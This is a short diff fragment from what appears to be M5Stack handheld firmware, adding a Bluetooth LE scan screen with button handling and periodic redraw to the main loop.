   } else {  // ST_MENU_CONFIG -- toggles repaint just their own row (snappy, no slide)
     if (menuSel == 0)      { soundOn = !soundOn; saveSettings(); drawMenuRow(menuSel, true, 0); }
@@ -3794,6 +4261,19 @@ void loop() {
     if ((millis() - lastTick) > 400) {
       lastTick = millis();
       drawBeaconScreen();
+    }
+    return;
+  }
+
+  if (appState == ST_BLE_SCAN) {
+    if (M5.BtnA.wasPressed() || M5.BtnB.pressedFor(800)) {
+      stopBleScan();
+      appState = ST_MENU_RECON; menuSel = 3; drawMenu(true);
+      return;
+    }
+    if ((millis() - bleLastRedraw) > 800) {
+      bleLastRedraw = millis();
+      drawBleScreen();
     }
     return;
   }
